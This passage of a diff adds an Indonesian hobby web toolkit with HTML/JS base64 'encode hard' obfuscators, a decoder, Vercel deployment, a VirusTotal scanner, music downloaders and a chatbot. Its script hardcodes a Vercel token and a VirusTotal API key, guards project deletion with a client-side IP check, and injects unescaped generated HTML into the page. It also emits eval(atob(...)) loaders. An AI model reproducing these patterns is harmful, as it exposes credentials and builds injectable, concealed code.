+    <button onclick="copyText()" style="padding:8px 16px;background:#22c55e;color:#0f172a;border:none;border-radius:6px;font-weight:bold;cursor:pointer">Salin 📋</button>
+    <button onclick="downloadFile()" style="padding:8px 16px;background:#facc15;color:#0f172a;border:none;border-radius:6px;font-weight:bold;cursor:pointer">Download 💾</button>
+  </div>
+
+  <pre id="output" style="margin-top:15px;background:#1e293b;padding:12px;border-radius:8px;color:#a7f3d0;white-space:pre-wrap;word-wrap:break-word">Hasil encode muncul di sini...</pre>
+</section>
+
+<script>
+function toBase64(str){return btoa(unescape(encodeURIComponent(str)));}
+function encodeBase64(){
+  const input=document.getElementById("input").value.trim();
+  if(!input)return alert("⚠️ Masukkan kode!");
+  const encoded=toBase64(input);
+  document.getElementById("output").textContent=
+  `<!-- ENCODE HARD 2X LEBIH BAGUS BY OBINXYZ-->
+  <!doctype html><html><body><script>document.write(decodeURIComponent(escape(atob('${encoded}'))));<\/script></body></html>`;
+}
+function encodeDouble(){
+  const input=document.getElementById("input").value.trim();
+  if(!input)return alert("⚠️ Masukkan kode!");
+  const encoded=toBase64(toBase64(input));
+  document.getElementById("output").textContent=
+  `<!-- ENCODE HARD 2X LEBIH BAGUS BY OBINXYZ-->
+  <!-- ENCODE HARD 2X LEBIH BAGUS BY OBINXYZ-->
+  <!doctype html><html><body><script>document.write(decodeURIComponent(escape(atob(atob('${encoded}')))));<\/script></body></html>`;
+}
+function copyText(){
+  const text=document.getElementById("output").textContent;
+  if(!text||text.includes("Hasil encode"))return alert("⚠️ Tidak ada teks!");
+  navigator.clipboard?.writeText(text).then(()=>alert("✅ Disalin ke clipboard!"))
+  .catch(()=>{const a=document.createElement("textarea");a.value=text;document.body.appendChild(a);a.select();document.execCommand("copy");a.remove();alert("✅ Disalin!");});
+}
+function downloadFile(){
+  const text=document.getElementById("output").textContent;
+  if(!text||text.includes("Hasil encode"))return alert("⚠️ Tidak ada teks!");
+  const blob=new Blob([text],{type:"text/html"});
+  const url=URL.createObjectURL(blob);
+  const a=document.createElement("a");
+  a.href=url;a.download="encoded_obinxyz.html";a.click();
+  URL.revokeObjectURL(url);
+}
+</script>
+<!-- Get Code Section -->
+<section class="space-y-6" id="decoder" style="font-family:Consolas;background:#0f172a;color:#e2e8f0;padding:30px;border-radius:10px;max-width:800px;margin:auto">
+  <h2 style="color:#38bdf8">🔐 Base64 HTML Decoder - OBINXYZ</h2>
+  <p style="color:#94a3b8">Tempel kode HTML yang berisi <code>atob('...')</code> untuk didekode menjadi hasil aslinya.</p>
+
+  <textarea id="input" placeholder="Tempel kode HTML di sini..." style="width:100%;height:140px;background:#1e293b;color:#f8fafc;border:1px solid #334155;border-radius:8px;padding:10px"></textarea>
+
+  <div style="margin-top:10px;display:flex;gap:10px;flex-wrap:wrap">
+    <button onclick="decodeBase64()" style="padding:8px 16px;background:#38bdf8;color:#0f172a;border:none;border-radius:6px;font-weight:bold;cursor:pointer">Decode 🔓</button>
+    <button onclick="copyText()" style="padding:8px 16px;background:#22c55e;color:#0f172a;border:none;border-radius:6px;font-weight:bold;cursor:pointer">Salin 📋</button>
+    <button onclick="downloadFile()" style="padding:8px 16px;background:#facc15;color:#0f172a;border:none;border-radius:6px;font-weight:bold;cursor:pointer">Download 💾</button>
+  </div>
+
+  <pre id="output" style="margin-top:15px;background:#1e293b;padding:12px;border-radius:8px;color:#a7f3d0;white-space:pre-wrap;word-wrap:break-word">Hasil decode akan muncul di sini...</pre>
+</section>
+
+<script>
+function decodeBase64() {
+  const input = document.getElementById("input").value;
+  const output = document.getElementById("output");
+
+  try {
+    // Cari pola atob('...')
+    const match = input.match(/atob\(['"]([^'"]+)['"]\)/);
+    if (!match) {
+      output.textContent = "⚠️ Tidak ditemukan format atob('...')";
+      return;
+    }
+
+    // Decode Base64
+    const decoded = atob(match[1]);
+    output.textContent = decoded;
+  } catch (err) {
+    // Tampilkan error hanya sekali
+    console.error("Decode error:", err);
+    output.textContent = "❌ Gagal decode! Pastikan format Base64 valid.";
+  }
+}
+
+function copyText() {
+  const text = document.getElementById("output").textContent;
+  navigator.clipboard.writeText(text).then(() => {
+    console.log("Teks disalin!");
+  });
+}
+
+function downloadFile() {
+  const text = document.getElementById("output").textContent;
+  const blob = new Blob([text], { type: "text/html" });
+  const link = document.createElement("a");
+  link.href = URL.createObjectURL(blob);
+  link.download = "decoded.html";
+  link.click();
+}
+</script>
+
+<script>
+function decodeBase64() {
+  try {
+    let input = document.getElementById("input").value.trim();
+    if (!input) return alert("⚠️ Masukkan kode HTML dulu!");
+    let match = input.match(/atob\('([^']+)'\)/);
+    if (!match) {
+      document.getElementById("output").textContent = "❌ Tidak ditemukan base64 di dalam kode!";
+      return;
+    }
+    let base64 = match[1];
+    let decoded = decodeURIComponent(escape(atob(base64)));
+    document.getElementById("output").textContent = decoded;
+  } catch (e) {
+    document.getElementById("output").textContent = "⚠️ Gagal decode: " + e.message;
+  }
+}
+
+function copyText() {
+  const output = document.getElementById("output").textContent;
+  if (!output || output.includes("Hasil decode")) {
+    alert("⚠️ Tidak ada teks untuk disalin!");
+    return;
+  }
+  navigator.clipboard?.writeText(output)
+    .then(() => alert("✅ Hasil berhasil disalin ke clipboard!"))
+    .catch(() => {
+      const a = document.createElement("textarea");
+      a.value = output;
+      document.body.appendChild(a);
+      a.select();
+      document.execCommand("copy");
+      a.remove();
+      alert("✅ Disalin ke clipboard!");
+    });
+}
+
+function downloadFile() {
+  const output = document.getElementById("output").textContent;
+  if (!output || output.includes("Hasil decode")) {
+    alert("⚠️ Tidak ada teks untuk diunduh!");
+    return;
+  }
+  const blob = new Blob([output], { type: "text/html" });
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement("a");
+  a.href = url;
+  a.download = "decoded_obinxyz.html";
+  a.click();
+  URL.revokeObjectURL(url);
+}
+</script>
+<!-- AI to Figure Section -->
+<section class="space-y-6" id="tofig" style="font-family:'Exo 2',sans-serif;background:#010107;color:#fff;padding:40px;border-radius:16px;max-width:900px;margin:auto;box-shadow:0 0 40px rgba(138,43,226,.25);position:relative;overflow:hidden">
+  <div id="stars"></div>
+  <div class="card" style="background:rgba(30,30,60,.35);backdrop-filter:blur(12px);border:1px solid rgba(138,43,226,.4);border-radius:20px;padding:2rem;position:relative;animation:float 6s ease-in-out infinite;">
+    <div class="logo" style="text-align:center;color:#fff;font-size:1.6rem;font-weight:700;letter-spacing:2px;margin-bottom:1.2rem;">
+      <i class="fa-solid fa-rocket" style="color:#00bfff;margin-right:.5rem;"></i> AI Image to Figure
+    </div>
+
+    <div id="error" class="hidden" style="color:#ff99cc;font-size:.85rem;margin-bottom:.8rem"></div>
+
+    <form id="form">
+      <div class="drop-area" id="dropArea" style="border:2px dashed rgba(138,43,226,.5);border-radius:15px;padding:2rem 1rem;text-align:center;color:#fff;transition:.3s;position:relative;overflow:hidden;">
+        <i class="fa-solid fa-cloud-moon fa-2x" style="color:#fff"></i>
+        <p>Upload gambar untuk diubah ke figure</p>
+        <input type="file" id="fileInp" accept="image/*" required style="position:absolute;width:100%;height:100%;left:0;top:0;opacity:0;cursor:pointer">
+        <div id="fileName" style="font-size:.9rem;margin-top:.5rem;color:#00bfff"></div>
+      </div>
+
+      <button class="btn" id="submitBtn" type="submit" style="width:100%;padding:.8rem;border:none;border-radius:30px;background:linear-gradient(90deg,#8a2be2,#4b0082);color:#fff;font-weight:600;cursor:pointer;margin-top:1rem;">
+        <i class="fa-solid fa-paper-plane"></i> Convert to Figure
+      </button>
+    </form>
+
+    <div id="progressBox" class="progress-box hidden" style="color:#fff;font-size:.9rem;margin-top:1rem">
+      Warping…
+      <div class="bar" style="width:100%;height:6px;background:rgba(255,255,255,.1);border-radius:3px;overflow:hidden">
+        <div id="bar" style="height:100%;width:0;background:linear-gradient(90deg,#00bfff,#8a2be2);box-shadow:0 0 10px #00bfff;transition:width .3s"></div>
+      </div>
+    </div>
+
+    <div id="resultBox" class="hidden" style="text-align:center;margin-top:1.2rem;">
+      <img id="resultImg" src="" alt="result" style="width:100%;border-radius:15px;box-shadow:0 0 30px rgba(138,43,226,.4)">
+      <br>
+      <a class="downBtn" id="downBtn" href="#" download="result.png" style="margin-top:.8rem;display:inline-block;padding:.6rem 1.4rem;background:#fff;color:#010107;border-radius:30px;text-decoration:none;font-weight:600;">
+        <i class="fa-solid fa-download"></i> Download
+      </a>
+    </div>
+  </div>
+</section>
+
+<script>
+// ==== Starfield ====
+const stars=document.getElementById('stars');
+for(let i=0;i<120;i++){
+  const s=document.createElement('span');
+  s.style.position='absolute';
+  s.style.left=Math.random()*100+'%';
+  s.style.top=Math.random()*100+'%';
+  s.style.width=s.style.height=Math.random()*2.5+'px';
+  s.style.background='#fff';
+  s.style.borderRadius='50%';
+  s.style.animation=`move ${120+Math.random()*40}s linear infinite`;
+  stars.appendChild(s);
+}
+const style=document.createElement('style');
+style.textContent=`@keyframes move{from{transform:translateY(0)}to{transform:translateY(-200vh)}}@keyframes float{0%,100%{transform:translateY(0)}50%{transform:translateY(-10px)}}`;
+document.head.appendChild(style);
+
+// ==== Logic ====
+const dropArea=document.getElementById('dropArea');
+const fileInp=document.getElementById('fileInp');
+const fileName=document.getElementById('fileName');
+const form=document.getElementById('form');
+const submitBtn=document.getElementById('submitBtn');
+const progressBox=document.getElementById('progressBox');
+const bar=document.getElementById('bar');
+const resultBox=document.getElementById('resultBox');
+const resultImg=document.getElementById('resultImg');
+const downBtn=document.getElementById('downBtn');
+const error=document.getElementById('error');
+
+/* Drag & Drop */
+['dragenter','dragover','dragleave','drop'].forEach(evt=>{
+  dropArea.addEventListener(evt,e=>{e.preventDefault();e.stopPropagation()});
+});
+['dragenter','dragover'].forEach(evt=>{
+  dropArea.addEventListener(evt,()=>dropArea.style.borderColor='#00bfff')
+});
+['dragleave','drop'].forEach(evt=>{
+  dropArea.addEventListener(evt,()=>dropArea.style.borderColor='rgba(138,43,226,.5)')
+});
+dropArea.addEventListener('drop',e=>{
+  const f=e.dataTransfer.files[0];
+  if(f&&f.type.startsWith('image')){fileInp.files=e.dataTransfer.files;changeFile()}
+});
+fileInp.addEventListener('change',changeFile);
+function changeFile(){
+  const f=fileInp.files[0];
+  fileName.textContent=f?f.name:'';
+}
+
+form.addEventListener('submit',async e=>{
+  e.preventDefault();
+  error.classList.add('hidden');
+  const f=fileInp.files[0];
+  if(!f)return err('Pilih gambar terlebih dahulu!');
+  submitBtn.disabled=true; progressBox.classList.remove('hidden'); resultBox.classList.add('hidden');
+  animateBar();
+  try{
+    const url=await upload(f);
+    const api=`https://api.fikmydomainsz.xyz/imagecreator/tofigur?url=${encodeURIComponent(url)}`;
+    const res=await fetch(api); const j=await res.json();
+    if(!j.status||!j.result)throw new Error(j.message||'API error');
+    resultImg.src=j.result; downBtn.href=j.result;
+    progressBox.classList.add('hidden'); resultBox.classList.remove('hidden');
+  }catch(e){err(e.message||'Gagal proses'); progressBox.classList.add('hidden')}
+  finally{submitBtn.disabled=false}
+});
+
+async function upload(f){
+  const fd=new FormData(); fd.append('files',f,f.name);
+  const r=await fetch('https://cdn.yupra.my.id/upload',{method:'POST',body:fd});
+  const j=await r.json();
+  if(j.success&&j.files?.[0])return 'https://cdn.yupra.my.id'+j.files[0].url;
+  throw new Error('Upload gagal');
+}
+function animateBar(){let w=0; bar.style.width='0'; const t=setInterval(()=>{w+=Math.random()*18; if(w>=90){clearInterval(t);w=90} bar.style.width=w+'%'},300)}
+function err(m){error.textContent=m; error.classList.remove('hidden')}
+</script>
+<!-- Deploy HTML Section -->
+<section class="hidden space-y-8" id="deploy">
+<div class="bg-card p-6 rounded-xl shadow space-y-4 border border-border">
+<input class="w-full p-3 rounded bg-bg border border-border" id="projectName" placeholder="Nama Project" type="text"/>
+<input accept=".html" class="w-full p-3 rounded bg-bg border border-border" id="htmlFile" type="file"/>
+<button class="bg-accent hover:bg-accent-hover text-white w-full p-3 rounded font-bold" onclick="deployHTML()">Deploy</button>
+<div class="flex gap-3 mt-2 hidden" id="deployActions">
+<button class="flex-1 bg-slate-700 text-white py-2 rounded" onclick="copyLink()">Salin Link</button>
+<button class="flex-1 bg-indigo-600 text-white py-2 rounded" onclick="viewSite()">Lihat Web</button>
+</div>
+</div>
+<div class="bg-card p-6 rounded-xl border border-border">
+<h2 class="text-lg font-semibold mb-3">📃 List Project</h2>
+<button class="bg-accent hover:bg-accent-hover text-white w-full p-3 rounded font-bold mb-3" onclick="listProjects()">Tampilkan</button>
+<div class="text-sm space-y-2" id="projectList"></div>
+</div>
+<div class="bg-card p-6 rounded-xl border border-border">
+<h2 class="text-lg font-semibold mb-2">🗑️ Hapus Project</h2>
+<select class="w-full p-3 rounded bg-bg border border-border mb-3" id="deleteProjectSelect">
+<option value="">Pilih Proyek untuk Dihapus</option>
+<!-- Proyek akan diisi melalui JavaScript -->
+</select>
+<button class="bg-red-600 hover:bg-red-700 text-white w-full p-3 rounded font-bold" onclick="deleteSelectedProject()">Hapus</button>
+</div>
+<div class="text-sm text-muted text-center mt-4" id="message"></div>
+</section>
+<section id="chatbot" class="hidden space-y-4">
+  <h1 class="text-2xl font-bold">🤖 OBINXYZ AI Assistant</h1>
+  <div class="bg-card rounded-xl border border-border flex flex-col h-[80vh] overflow-hidden">
+    <div class="bg-slate-800 p-4 text-center font-bold">OBINXYZ AI</div>
+    <div id="chatBox" class="flex-1 p-4 overflow-y-auto space-y-2"></div>
+    <div class="flex p-3 bg-slate-900">
+      <input id="userInput" type="text" placeholder="Ketik pesan..." onkeypress="handleEnter(event)" class="flex-1 p-2 rounded bg-slate-700 text-white mr-2 border border-slate-600">
+      <button onclick="sendMessage()" class="bg-accent hover:bg-accent-hover text-white px-4 py-2 rounded font-bold">➤</button>
+    </div>
+  </div>
+</section>
+<section class="hidden space-y-6" id="scan">
+<h1 class="text-2xl font-bold">🔍 Scan Phishing</h1>
+<div class="bg-card p-6 rounded-xl border border-border space-y-4">
+<input class="w-full p-3 rounded bg-bg border border-border text-white" id="scanUrl" placeholder="Masukkan URL untuk di-scan" type="url"/>
+<input class="w-full p-3 rounded bg-bg border border-border text-white" id="scanFile" type="file"/>
+<button class="bg-red-600 hover:bg-red-700 text-white w-full p-3 rounded font-bold" onclick="scanPhishing()">🚨 Scan Sekarang</button>
+<div class="text-sm text-white mt-4" id="scanResult"></div>
+</div>
+</section>
+</main>
+<script>
+    const vercel = 'XtZHUcWVg0uiB40DF7i0mv2A';
+    const adminIP = '180.254.67.23';
+    let lastEncodedCode = "";
+    let lastDeployedURL = "";
+
+    function toggleSidebar() {
+      const sidebar = document.getElementById('sidebar');
+      sidebar.classList.toggle('translate-x-full');
+      sidebar.classList.toggle('show');
+    }
+
+    function showSection(id) {
+      document.querySelectorAll('main > section').forEach(s => s.classList.add('hidden'));
+      document.getElementById(id).classList.remove('hidden');
+
+      // Tampilkan pemberitahuan jika menu Deploy dipilih
+      if (id === 'deploy') {
+        document.getElementById('notification').classList.remove('hidden');
+        setTimeout(() => {
+          document.getElementById('notification').classList.add('opacity-0');
+        }, 5000);
+      }
+    }
+
+    function closeNotification() {
+      document.getElementById('notification').classList.add('opacity-0');
+      setTimeout(() => {
+        document.getElementById('notification').classList.add('hidden');
+      }, 200);
+    }
+
+    async function generateHTML() {
+      const prompt = document.getElementById('prompt').value;
+      const resBox = document.getElementById('result');
+      if (!prompt) return swalError('⚠️ Prompt tidak boleh kosong.');
+      resBox.innerHTML = '⏳ Membuat HTML...';
+      try {
+        const query = URIComponent(prompt + " jangan berikan respon lain selain kode html utuh");
+        const res = await fetch(`https://zell.web.id/ai/blackbox?text=${query}`);
+        const data = await res.json();
+        const htmlCode = data.result.match(/<!DOCTYPE html[\s\S]*<\/html>/i)?.[0];
+        if (!htmlCode) return resBox.innerHTML = '❌ HTML tidak valid.';
+        const rand = Math.floor(100000 + Math.random() * 900000);
+        const filename = `OBINXYZ${rand}.html`;
+        resBox.innerHTML = `
+          <h2 class='text-xl font-bold'>✅ HTML Siap Digunakan</h2>
+          <div class='flex flex-wrap gap-3 my-3'>
+            <button onclick="downloadFile('${filename}', \`${htmlCode}\`)" class='bg-green-600 text-white px-4 py-2 rounded'>🔽 Download</button>
+            <button onclick="togglePreview(\`${htmlCode}\`)" class='bg-indigo-600 text-white px-4 py-2 rounded'>👁️ Preview</button>
+            <button onclick="toggleSource(\`${htmlCode}\`)" class='bg-yellow-600 text-white px-4 py-2 rounded'>📜 Source</button>
+            <button onclick="copyCode(\`${htmlCode}\`)" class='bg-slate-700 text-white px-4 py-2 rounded'>📋 Salin</button>
+          </div>
+          <div id='previewBox' class='hidden w-full h-[500px]'><iframe id='previewIframe' class='w-full h-full'></iframe></div>
+          <textarea id='sourceBox' readonly class='hidden w-full h-80 bg-black text-green-400 p-3 rounded'></textarea>`;
+      } catch {
+        resBox.innerHTML = '❌ SORRY CUY,API NYA MOKAD.';
+      }
+    }
+
+    function downloadFile(name, content) {
+      const a = document.createElement('a');
+      a.href = URL.createObjectURL(new Blob([content], { type: 'text/html' }));
+      a.download = name;
+      a.click();
+    }
+
+    function togglePreview(code) {
+      const frame = document.getElementById('previewIframe');
+      document.getElementById('previewBox').classList.toggle('hidden');
+      frame.contentWindow.document.open();
+      frame.contentWindow.document.write(code);
+      frame.contentWindow.document.close();
+    }
+
+    function toggleSource(code) {
+      const box = document.getElementById('sourceBox');
+      box.classList.toggle('hidden');
+      box.value = code;
+    }
+
+
+    function copyCode(code) {
+      navigator.clipboard.writeText(code);
+      alert('✅ Disalin ke clipboard!');
+    }
+
+    async function deployHTML() {
+      const name = document.getElementById('projectName').value.toLowerCase().replace(/[^a-z0-9-_]/g, '');
+      const file = document.getElementById('htmlFile').files[0];
+      if (!file || !name) return swalError('❌ Lengkapi nama dan file!');
+      const buffer = await file.arrayBuffer();
+      const base64 = btoa(String.fromCharCode(...new Uint8Array(buffer)));
+      await fetch('https://api.vercel.com/v9/projects', {
+        method: 'POST',
+        headers: { Authorization: `Bearer ${vercel}`, 'Content-Type': 'application/json' },
+        body: JSON.stringify({ name })
+      });
+      const deploy = await fetch('https://api.vercel.com/v13/deployments', {
+        method: 'POST',
+        headers: { Authorization: `Bearer ${vercel}`, 'Content-Type': 'application/json' },
+        body: JSON.stringify({ name, project: name, target: 'production', files: [{ file: 'index.html', data: base64, encoding: 'base64' }] })
+      });
+      const data = await deploy.json();
+      lastDeployedURL = `https://${data.name}.vercel.app`;
+      document.getElementById('deployActions').style.display = 'flex';
+    }
+
+    function copyLink() {
+      navigator.clipboard.writeText(lastDeployedURL);
+    }
+
+    function viewSite() {
+      window.open(lastDeployedURL, '_blank');
+    }
+
+    async function listProjects() {
+      const res = await fetch('https://api.vercel.com/v9/projects', {
+        headers: { Authorization: `Bearer ${vercel}` }
+      });
+      const data = await res.json();
+      document.getElementById('projectList').innerHTML =
+        data.projects.map(p => `🔹 ${p.name} — <a class='underline' href='https://${p.name}.vercel.app' target='_blank'>${p.name}.vercel.app</a>`).join('<br>');
+      
+  
+      const deleteProjectSelect = document.getElementById('deleteProjectSelect');
+      deleteProjectSelect.innerHTML = '<option value="">Pilih Proyek untuk Dihapus</option>';
+      data.projects.forEach(p => {
+        const option = document.createElement('option');
+        option.value = p.name;
+        option.textContent = p.name;
+        deleteProjectSelect.appendChild(option);
+      });
+    }
+
+    async function deleteSelectedProject() {
+      const name = document.getElementById('deleteProjectSelect').value;
+      if (!name) return swalError("Pilih proyek yang ingin dihapus.");
+      
+      const ip = await (await fetch('https://api64.ipify.org?format=json')).json();
+      if (ip.ip !== adminIP) return document.getElementById('message').innerText = '❌ Akses ditolak Khusus OBINXYZ';
+      
+      const res = await fetch(`https://api.vercel.com/v9/projects/${name}`, {
+        method: 'DELETE',
+        headers: { Authorization: `Bearer ${vercel}` }
+      });
+      
+      document.getElementById('message').innerText =
+        res.status === 204 ? `✅ Project ${name} dihapus.` : `❌ Gagal hapus: ${res.status}`;
+      
+     
+      listProjects();
+    }
+
+    function encodeHard() {
+      const fileInput = document.getElementById('fileInput');
+      const file = fileInput.files[0];
+      if (!file) return swalError("Pilih file .js terlebih dahulu.");
+      const reader = new FileReader();
+      reader.onload = function(e) {
+        const code = e.target.result;
+        const base64 = btoa(unescape(encodeURIComponent(code)));
+        const obfuscated = `// Encoded Hard by OBINXYZ Official\n(function(){\n  const decode = Function("return decodeURIComponent(escape(atob('${base64}')))")();\n  eval(decode);\n})();`;
+        lastEncodedCode = obfuscated;
+        swalSuccess("Encode Hard berhasil!");
+      };
+      reader.readAsText(file);
+    }
+    async function scanPhishing() {
+  const fileInput = document.getElementById('scanFile').files[0];
+  const url = document.getElementById('scanUrl').value.trim();
+  const resultBox = document.getElementById('scanResult');
+  resultBox.innerHTML = '⏳ Memproses...';
+
+  try {
+    if (url) {
+      const res = await fetch('https://www.virustotal.com/api/v3/urls', {
+        method: 'POST',
+        headers: {
+          'x-apikey': 'ee62a24e2a374b58c8779bc1fb4033d5889435c5c2c267d42c76223e7ea1c4af',
+          'Content-Type': 'application/x-www-form-urlencoded'
+        },
+        body: `url=${encodeURIComponent(url)}`
+      });
+      const { data } = await res.json();
+      const analysisId = data.id;
+      const analysis = await fetch(`https://www.virustotal.com/api/v3/analyses/${analysisId}`, {
+        headers: { 'x-apikey': 'ee62a24e2a374b58c8779bc1fb4033d5889435c5c2c267d42c76223e7ea1c4af' }
+      });
+      const analysisResult = await analysis.json();
+      const stats = analysisResult.data.attributes.stats;
+      resultBox.innerHTML = `💡 Hasil Scan URL:<br>✅ Clean: ${stats.harmless}<br>⚠️ Dicurigai: ${stats.suspicious}<br>❌ Berbahaya: ${stats.malicious}`;
+    } else if (fileInput) {
+      const formData = new FormData();
+      formData.append("file", fileInput);
+      const upload = await fetch("https://www.virustotal.com/api/v3/files", {
+        method: "POST",
+        headers: { "x-apikey": "ee62a24e2a374b58c8779bc1fb4033d5889435c5c2c267d42c76223e7ea1c4af" },
+        body: formData
+      });
+      const uploadData = await upload.json();
+      const fileId = uploadData.data.id;
+      const analysis = await fetch(`https://www.virustotal.com/api/v3/analyses/${fileId}`, {
+        headers: { "x-apikey": "ee62a24e2a374b58c8779bc1fb4033d5889435c5c2c267d42c76223e7ea1c4af" }
+      });
+      const analysisData = await analysis.json();
+      const stats = analysisData.data.attributes.stats;
+      resultBox.innerHTML = `📄 Hasil Scan File:<br>✅ Clean: ${stats.harmless}<br>⚠️ Dicurigai: ${stats.suspicious}<br>❌ Berbahaya: ${stats.malicious}`;
+    } else {
+      swalError("Masukkan URL atau file untuk dipindai!");
+    }
+  } catch (e) {
+    swalError("Apikey VirusTotal Gw Mokad.");
+    console.error(e);
+  }
+}
+
+    function downloadOutput() {
+      if (!lastEncodedCode) return swalError("Belum ada hasil encode.");
+      const blob = new Blob([lastEncodedCode], { type: 'text/javascript' });
+      const link = document.createElement('a');
+      link.href = URL.createObjectURL(blob);
+      link.download = 'message-encoded.js';
+      link.click();
+      swalSuccess("File berhasil diunduh!");
+    }
+
+    function swalSuccess(message) {
+      Swal.fire({ icon: "success", title: "Berhasil!", text: message, timer: 2500, showConfirmButton: false });
+    }
+
+    function swalError(message) {
+      Swal.fire({ icon: "error", title: "Oops!", text: message, timer: 3000, showConfirmButton: false });
+    }
+    let htmlCache = '';
+let currentURL = '';
+
+async function ambilWebsite() {
+  const url = document.getElementById('urlInput').value.trim();
+  currentURL = url;
+  if (!url.startsWith("http")) {
+    return swalError("Gunakan URL valid diawali http/https");
+  }
+
+  const proxy = "https://api.allorigins.win/raw?url=" + encodeURIComponent(url);
+
+  try {
+    const res = await fetch(proxy);
+    if (!res.ok) throw new Error("Gagal mengambil website.");
+    const html = await res.text();
+    htmlCache = html;
+    document.getElementById('previewArea').classList.remove('hidden');
+    tampilkanPreview();
+    swalSuccess("Berhasil mengambil website.");
+  } catch (e) {
+    swalError("Gagal: " + e.message);
+  }
+}
+
+function tampilkanPreview() {
+  const frame = document.getElementById('previewFrame');
+  document.getElementById('previewFrame').classList.remove('hidden');
+  document.getElementById('kodeHTML').classList.add('hidden');
+  frame.srcdoc = htmlCache;
+}
+
+function tampilkanKode() {
+  const codeBox = document.getElementById('kodeHTML');
+  codeBox.classList.remove('hidden');
+  document.getElementById('previewFrame').classList.add('hidden');
+  codeBox.textContent = htmlCache;
+}
+
+function salinKode() {
+  if (!htmlCache) return swalError("Belum ada kode untuk disalin.");
+  navigator.clipboard.writeText(htmlCache)
+    .then(() => swalSuccess("Kode berhasil disalin!"))
+    .catch(() => swalError("Gagal menyalin kode."));
+}
+async function cariLagu() {
+  const query = document.getElementById('laguQuery').value.trim();
+  const resultDiv = document.getElementById('laguResult');
+  resultDiv.innerHTML = '';
+
+  if (!query) {
+    Swal.fire('Gagal', 'Ketik nama lagu terlebih dahulu!', 'warning');
+    return;
+  }
+
+  Swal.fire({
+    title: 'Mencari...',
+    text: 'Sedang mencari lagu, tunggu sebentar...',
+    allowOutsideClick: false,
+    didOpen: () => {
+      Swal.showLoading();
+    }
+  });
+
+  try {
+    const res = await fetch(`https://ochinpo-helper.hf.space/yt?query=${encodeURIComponent(query)}`);
+    const data = await res.json();
+    Swal.close();
+
+    if (!data.result || !data.result.download || !data.result.download.audio) {
+      Swal.fire('Tidak Ditemukan', 'Lagu tidak ditemukan.', 'error');
+      return;
+    }
+
+    const audioUrl = data.result.download.audio;
+
+    Swal.fire('Berhasil', 'Lagu berhasil ditemukan!', 'success');
+
+    resultDiv.innerHTML = `
+      <div class="space-y-3">
+        <h3 class="text-lg font-semibold text-green-400">✅ Lagu ditemukan</h3>
+        <audio controls autoplay class="w-full rounded border border-border">
+          <source src="${audioUrl}" type="audio/mpeg" />
+          Browser tidak mendukung audio.
+        </audio>
+        <a href="${audioUrl}" download="lagu.mp3">
+          <button class="bg-green-600 hover:bg-green-700 text-white w-full py-2 rounded font-bold">⬇️ Download MP3</button>
+        </a>
+      </div>
+    `;
+  } catch (error) {
+    console.error(error);
+    Swal.fire('Error', 'Terjadi kesalahan saat mencari lagu.', 'error');
+  }
+}
+async function sendMessage() {
+  const userInput = document.getElementById("userInput");
+  const message = userInput.value.trim();
+  if (!message) return;
+  addMessage(message, "user");
+  userInput.value = "";
+
+  showTypingIndicator();
+
+  try {
+    const response = await axios.post("https://luminai.my.id/", {
+      content: message,
+      user: "User",
+      prompt: `Nama kamu adalah OBINXYZ-Ai, sebuah AI yang dirancang oleh OBINXYZ untuk menjadi asisten virtual yang hebat...`
+    });
+
+    setTimeout(() => {
+      removeTypingIndicator();
+      const botReply = response.data.result || "Error: Tidak ada respons dari server.";
+      addMessage(botReply.replace(/\\n/g, "\n"), "bot");
+    }, 1000);
+  } catch (err) {
+    removeTypingIndicator();
+    addMessage("❌ Error: " + err.message, "bot");
+  }
+
+  scrollToBottom();
+}
+
+function addMessage(text, sender) {
+  const chatBox = document.getElementById("chatBox");
+  const container = document.createElement("div");
+  const messageDiv = document.createElement("div");
+
+  container.className = `flex ${sender === 'user' ? 'justify-end' : 'justify-start'}`;
+  messageDiv.className = `rounded-xl p-3 max-w-[75%] whitespace-pre-line text-sm ${sender === 'user' ? 'bg-blue-600 text-white' : 'bg-slate-700 text-white'}`;
+  messageDiv.innerText = text;
+
+  container.appendChild(messageDiv);
+  chatBox.appendChild(container);
+  scrollToBottom();
+}
+
+function showTypingIndicator() {
+  const chatBox = document.getElementById("chatBox");
+  const container = document.createElement("div");
+  container.id = "typingIndicator";
+  container.className = "flex justify-start";
+  container.innerHTML = `
+    <div class="bg-slate-700 p-3 rounded-xl flex gap-1">
+      <span class="w-2 h-2 bg-white rounded-full animate-bounce"></span>
+      <span class="w-2 h-2 bg-white rounded-full animate-bounce [animation-delay:.2s]"></span>
+      <span class="w-2 h-2 bg-white rounded-full animate-bounce [animation-delay:.4s]"></span>
+    </div>
+  `;
+  chatBox.appendChild(container);
+  scrollToBottom();
+}
+
+function removeTypingIndicator() {
+  const typing = document.getElementById("typingIndicator");
+  if (typing) typing.remove();
+}
+
+function scrollToBottom() {
+  setTimeout(() => {
+    const chatBox = document.getElementById("chatBox");
+    chatBox.scrollTop = chatBox.scrollHeight;
+  }, 100);
+}
+
+function handleEnter(event) {
+  if (event.key === "Enter") {
+    event.preventDefault();
+    sendMessage();
+  }
+}
+async function buildAPK() {
+  const url = document.getElementById("url").value.trim();
+  const name = document.getElementById("name").value.trim();
+
+  if (!url || !name) {
+    return Swal.fire('❌ Gagal', 'URL dan nama aplikasi wajib diisi!', 'error');
+  }
+
+
+  return Swal.fire({
+    icon: 'error',
+    title: '❌ Sorry Bang',
+    text: 'Fitur ini Privat Khusus OBINXYZ👻',
+    confirmButtonText: 'OK'
+  });
+}
+async function searchSpotify() {
+  const query = document.getElementById('query').value.trim();
+  const resultDiv = document.getElementById('result');
+  resultDiv.innerHTML = '';
+
+  if (!query) {
+    Swal.fire('Masukkan judul lagu!', 'Contoh: Night Changes', 'warning');
+    return;
+  }
+
+  Swal.fire({
+    title: 'Mencari...',
+    text: 'Sedang mencari lagu di Spotify...',
+    didOpen: () => Swal.showLoading()
+  });
+
+  try {
+    const searchUrl = `https://zenz.biz.id/search/spotify?query=${encodeURIComponent(query)}`;
+    const res = await fetch(searchUrl);
+    const json = await res.json();
+
+    if (!json.status || !json.result?.length) {
+      Swal.fire('Lagu tidak ditemukan 😌', 'Coba judul lain!', 'error');
+      return;
+    }
+
+    const track = json.result[0];
+    const { title, artist, album, url, cover } = track;
+
+    const dlUrl = `https://zenz.biz.id/downloader/spotify?url=${encodeURIComponent(url)}`;
+    const dlRes = await fetch(dlUrl);
+    const dlJson = await dlRes.json();
+
+    if (!dlJson.status || !dlJson.data?.download) {
+      Swal.fire('Gagal Mendapatkan Audio 😅', 'Coba lagi nanti', 'error');
+      return;
+    }
+
